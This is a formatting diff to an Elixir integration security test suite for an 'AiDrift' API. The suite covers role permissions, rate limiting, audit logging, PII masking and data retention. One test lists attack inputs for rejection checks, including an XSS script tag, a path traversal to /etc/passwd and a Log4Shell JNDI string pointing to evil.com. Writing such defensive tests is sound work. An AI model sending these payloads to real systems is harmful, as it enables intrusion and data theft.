@@ -55,9 +55,10 @@ defmodule AiDrift.Integration.SecurityTest do
       assert conn.resp_body =~ "unauthorized"
 
       # Verify audit log captured unauthorized attempt
-      logs = capture_log(fn ->
-        AuditLogger.log_unauthorized_access("/api/events", nil)
-      end)
+      logs =
+        capture_log(fn ->
+          AuditLogger.log_unauthorized_access("/api/events", nil)
+        end)
 
       assert logs =~ "unauthorized_access"
     end
@@ -89,7 +90,8 @@ defmodule AiDrift.Integration.SecurityTest do
         |> put_req_header("x-api-key", "viewer_key")
         |> get("/api/events?model_name=test_model")
 
-      assert conn.status == 200  # Can read
+      # Can read
+      assert conn.status == 200
 
       # Try to create event as viewer
       event = %{
@@ -107,7 +109,8 @@ defmodule AiDrift.Integration.SecurityTest do
         |> put_req_header("x-api-key", "viewer_key")
         |> post("/api/events", Jason.encode!(event))
 
-      assert conn.status == 403  # Forbidden
+      # Forbidden
+      assert conn.status == 403
       assert conn.resp_body =~ "insufficient permissions"
 
       # Try to delete as viewer
@@ -136,7 +139,8 @@ defmodule AiDrift.Integration.SecurityTest do
         |> put_req_header("x-api-key", "operator_key")
         |> post("/api/events", Jason.encode!(event))
 
-      assert conn.status == 201  # Can create
+      # Can create
+      assert conn.status == 201
 
       # But cannot manage API keys
       conn =
@@ -145,7 +149,8 @@ defmodule AiDrift.Integration.SecurityTest do
         |> put_req_header("x-api-key", "operator_key")
         |> post("/api/admin/api-keys", Jason.encode!(%{name: "new_key", role: "viewer"}))
 
-      assert conn.status == 403  # Cannot manage API keys
+      # Cannot manage API keys
+      assert conn.status == 403
     end
 
     test "admin role has full access" do
@@ -192,24 +197,25 @@ defmodule AiDrift.Integration.SecurityTest do
       {:ok, _} = APIAuth.create_api_key(api_key, :operator)
 
       # Send many requests rapidly
-      results = Enum.map(1..150, fn i ->
-        event = %{
-          "id" => "rate-test-#{i}",
-          "timestamp" => DateTime.utc_now() |> DateTime.to_iso8601(),
-          "model_name" => "test_model",
-          "features" => %{"value" => Float.round(:rand.uniform(), 2)},
-          "prediction" => :rand.uniform(),
-          "confidence" => :rand.uniform()
-        }
+      results =
+        Enum.map(1..150, fn i ->
+          event = %{
+            "id" => "rate-test-#{i}",
+            "timestamp" => DateTime.utc_now() |> DateTime.to_iso8601(),
+            "model_name" => "test_model",
+            "features" => %{"value" => Float.round(:rand.uniform(), 2)},
+            "prediction" => :rand.uniform(),
+            "confidence" => :rand.uniform()
+          }
 
-        conn =
-          build_conn()
-          |> put_req_header("content-type", "application/json")
-          |> put_req_header("x-api-key", api_key)
-          |> post("/api/events", Jason.encode!(event))
+          conn =
+            build_conn()
+            |> put_req_header("content-type", "application/json")
+            |> put_req_header("x-api-key", api_key)
+            |> post("/api/events", Jason.encode!(event))
 
-        conn.status
-      end)
+          conn.status
+        end)
 
       # Count successful vs rate limited
       successful = Enum.count(results, &(&1 in [200, 201]))
@@ -221,37 +227,39 @@ defmodule AiDrift.Integration.SecurityTest do
 
       # Should enforce rate limit
       assert rate_limited > 0
-      assert successful <= 100  # Should not exceed rate limit
+      # Should not exceed rate limit
+      assert successful <= 100
     end
 
     test "audit trail captures all security events" do
-      logs = capture_log(fn ->
-        # Failed authentication
-        conn =
-          build_conn()
-          |> put_req_header("content-type", "application/json")
-          |> post("/api/events", Jason.encode!(%{}))
+      logs =
+        capture_log(fn ->
+          # Failed authentication
+          conn =
+            build_conn()
+            |> put_req_header("content-type", "application/json")
+            |> post("/api/events", Jason.encode!(%{}))
 
-        # Failed authorization
-        conn =
-          build_conn()
-          |> put_req_header("x-api-key", "viewer_key")
-          |> delete("/api/events/123")
+          # Failed authorization
+          conn =
+            build_conn()
+            |> put_req_header("x-api-key", "viewer_key")
+            |> delete("/api/events/123")
 
-        # Successful admin action
-        conn =
-          build_conn()
-          |> put_req_header("x-api-key", "admin_key")
-          |> get("/api/admin/audit-logs")
-      end)
+          # Successful admin action
+          conn =
+            build_conn()
+            |> put_req_header("x-api-key", "admin_key")
+            |> get("/api/admin/audit-logs")
+        end)
 
       # Check audit entries
       audit_entries = AuditLogger.get_recent_entries(10)
 
       # Should have entries for security events
       assert Enum.any?(audit_entries, fn entry ->
-        entry.action in ["unauthorized_access", "permission_denied", "admin_access"]
-      end)
+               entry.action in ["unauthorized_access", "permission_denied", "admin_access"]
+             end)
     end
 
     test "prevents SQL injection attacks" do
@@ -262,8 +270,10 @@ defmodule AiDrift.Integration.SecurityTest do
         "<script>alert('XSS')</script>",
         "../../etc/passwd",
         "%00",
-        "{{7*7}}",  # Template injection
-        "${jndi:ldap://evil.com/a}"  # Log4Shell pattern
+        # Template injection
+        "{{7*7}}",
+        # Log4Shell pattern
+        "${jndi:ldap://evil.com/a}"
       ]
 
       Enum.each(malicious_inputs, fn input ->
@@ -371,7 +381,8 @@ defmodule AiDrift.Integration.SecurityTest do
       conn =
         conn
         |> put_session(:user_role, :admin)
-        |> configure_session(renew: true)  # Force new session
+        # Force new session
+        |> configure_session(renew: true)
 
       # Session ID should change after privilege escalation
       new_session_id = get_session(conn, :session_id)
@@ -394,9 +405,10 @@ defmodule AiDrift.Integration.SecurityTest do
         "confidence" => 0.9
       }
 
-      logs = capture_log(fn ->
-        EventIngestion.ingest(event_with_pii)
-      end)
+      logs =
+        capture_log(fn ->
+          EventIngestion.ingest(event_with_pii)
+        end)
 
       # PII should be masked in logs
       refute logs =~ "user@example.com"
@@ -411,16 +423,17 @@ defmodule AiDrift.Integration.SecurityTest do
       # Create old events that should be purged
       old_timestamp = DateTime.utc_now() |> DateTime.add(-31, :day)
 
-      old_events = Enum.map(1..10, fn i ->
-        %{
-          "id" => "old-#{i}",
-          "timestamp" => DateTime.to_iso8601(old_timestamp),
-          "model_name" => "retention_test",
-          "features" => %{"value" => i},
-          "prediction" => 0.5,
-          "confidence" => 0.9
-        }
-      end)
+      old_events =
+        Enum.map(1..10, fn i ->
+          %{
+            "id" => "old-#{i}",
+            "timestamp" => DateTime.to_iso8601(old_timestamp),
+            "model_name" => "retention_test",
+            "features" => %{"value" => i},
+            "prediction" => 0.5,
+            "confidence" => 0.9
+          }
+        end)
 
       Enum.each(old_events, &EventIngestion.ingest/1)
 
@@ -431,9 +444,8 @@ defmodule AiDrift.Integration.SecurityTest do
       assert purged_count > 0
 
       # Verify old events are gone
-      old_events_remaining = EventStore.get_events_before(
-        DateTime.utc_now() |> DateTime.add(-30, :day)
-      )
+      old_events_remaining =
+        EventStore.get_events_before(DateTime.utc_now() |> DateTime.add(-30, :day))
 
       assert length(old_events_remaining) == 0
     end
